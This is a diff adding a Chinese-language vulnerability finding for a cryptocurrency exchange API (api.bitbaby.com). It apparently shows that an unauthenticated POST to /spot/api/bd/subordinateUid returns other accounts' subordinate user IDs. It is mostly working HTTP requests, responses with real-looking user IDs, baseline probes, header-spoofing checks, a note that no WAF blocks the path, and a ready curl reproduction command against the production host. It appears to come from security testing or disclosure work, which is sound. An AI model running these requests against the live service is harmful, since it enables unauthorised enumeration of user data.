@@ -1,0 +1,66 @@
+### 接口
+POST /spot/api/bd/subordinateUid
+Host: api.bitbaby.com   (web-api.bitbaby.com 同路径同行为)
+Content-Type: application/json
+（bd-rankings-act, operationId=getSubordinateUids）
+requestBody  = 裸 JSON array<int32>（无 sign / roundId / uid 字段）
+response     = CommonResultListInteger{ code, msg, data: array<int32>, succ }
+
+### 阳性
+POST /spot/api/bd/subordinateUid HTTP/1.1
+Host: api.bitbaby.com
+Content-Type: application/json
+
+[1000560]
+
+HTTP/1.1 200
+{"code":"0","msg":"Succeed","data":[1002238,1001352,1002244,1000819],"message":null,"succ":true}
+
+### 阴性（同构不存在 uid）
+POST /spot/api/bd/subordinateUid HTTP/1.1
+Host: api.bitbaby.com
+Content-Type: application/json
+
+[999999771]
+
+HTTP/1.1 200
+{"code":"0","msg":"Succeed","data":[],"succ":true}
+
+### 反序列化基线（非 JSON 体）
+POST /spot/api/bd/subordinateUid HTTP/1.1
+Host: api.bitbaby.com
+Content-Type: application/json
+
+zznotjson
+
+HTTP/1.1 200
+{"code":"10001","msg":"An abnormal system, please contact the administrator.","data":null,"succ":false}
+
+### 同 context 登录门反证
+POST /spot/api/receive_reward HTTP/1.1
+Host: api.bitbaby.com
+Content-Type: application/json
+
+{}
+
+HTTP/1.1 200
+{"code":"10002","msg":"Not logged-in"}
+
+### 四基线汇总
+空体                       -> 200 code=10001
+'zznotjson'                -> 200 code=10001   (真实 @RequestBody 绑定)
+'[]'                       -> 200 code=10001
+POST /bd/rankings/collect -d '{"execDate":"<today>T00:00:00.000Z"}' -> 200 code=0  (同 controller 真 handler 存活)
+
+### 不存在 uid 阴性集（全部 200 / code=0 / data=[]）
+[999999771] [2000000001] [2000000002] [0] ["999999771"]  以及 100 个不存在 uid
+[99999999999]  (超出 int32) -> code=10001
+
+### 其它观察
+- 头 Exchange-User / Exchange-Uid: 2000000001 不改变语义（仍 data=[]），说明服务端不从这些头取身份。
+- GET /bd/subordinateUid?uid=999999771 与无参 GET -> code=10001，仅 POST 裸数组可达。
+- 全程无 WAF 405（对比同族 /operations/api 在 api.bitbaby.com 上部分写接口被阿里云 WAF 405）。
+
+### 复现命令
+curl -sk --noproxy '*' -X POST 'https://api.bitbaby.com/spot/api/bd/subordinateUid' \
+  -H 'Content-Type: application/json' -A '<UA>' --data '[1000560]'
